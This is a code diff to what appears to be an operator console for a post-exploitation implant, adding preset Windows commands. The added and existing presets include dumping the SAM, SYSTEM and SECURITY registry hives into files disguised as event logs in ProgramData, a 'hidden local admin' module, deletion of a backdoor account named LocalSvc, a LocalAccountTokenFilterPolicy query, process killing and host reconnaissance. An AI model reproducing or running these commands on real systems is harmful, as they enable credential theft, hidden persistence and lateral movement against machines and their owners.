@@ -50,12 +50,13 @@ MODULE_DESC = {
     'kill':      'commit suicide',
     'dumphives': 'dump registry hives',
     'stomp':     'timestomp preset paths',
+    'newadmin':   'hidden local admin',
 }
 
 PRESETS = {
     'ppid': 'powershell -nop -c "$a=Get-CimInstance Win32_Process;$m=$a|?{$_.ProcessId -eq $PID};$c=$a|?{$_.ProcessId -eq $m.ParentProcessId};$h=$a|?{$_.ProcessId -eq $c.ParentProcessId};$h.Name+\' PID:\'+[string]$h.ProcessId"',
     'info': 'hostname & whoami & systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type" /C:"System Locale"',
-    'ps': 'tasklist',
+    'ps': 'tasklist /v /fo list',
     'netstat': 'netstat -ano',
     'env': 'set',
     'drives': 'fsutil fsinfo drives',
@@ -69,13 +70,23 @@ PRESETS = {
     'whoami': 'whoami',
     'priv': 'whoami /priv',
     'ls':'dir',
+
     'dir:users':'dir c:\\users',
+    'dir:programdata':'dir c:\\Programdata',
+    'dir:events':'dir c:\\Programdata\\Events',
+    'dir:tasks':'dir c:\\Programdata\\Tasks',
 
     'list:group':'net localgroup',
     
     'man:dumphives':'(if exist "C:\\ProgramData\\Events" rmdir /s /q "C:\\ProgramData\\Events") & mkdir "C:\\ProgramData\\Events" & reg save hklm\\sam C:\\ProgramData\\Events\\Jobs.evt /y & reg save hklm\\system C:\\ProgramData\\Events\\Logs.evt /y & reg save hklm\\security C:\\ProgramData\\Events\\Errors.evt /y',
     
+    'mkdir:tasks':'if not exist "C:\\ProgramData\\Tasks" mkdir "C:\\ProgramData\\Tasks"',
     'clean:events':'if exist "C:\\ProgramData\\Events" rmdir /s /q "C:\\ProgramData\\Events"',
+    'clean:tasks':'if exist "C:\\ProgramData\\Tasks" rmdir /s /q "C:\\ProgramData\\Tasks"',
+    'clean:user':'net user LocalSvc /delete',
+    'pskill':'taskkill /PID',
+
+    'reg:token':'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v LocalAccountTokenFilterPolicy',
 }
 
 def load_modules():
@@ -313,7 +324,7 @@ class MouseLexer(Lexer):
         return get_line
 
 PT_STYLE = Style.from_dict({
-    'cmd': '#87ceeb',
+    'cmd': '#87d3f8',
     'prompt': '#808080',
     'prompt-active': '#d70000',
 })
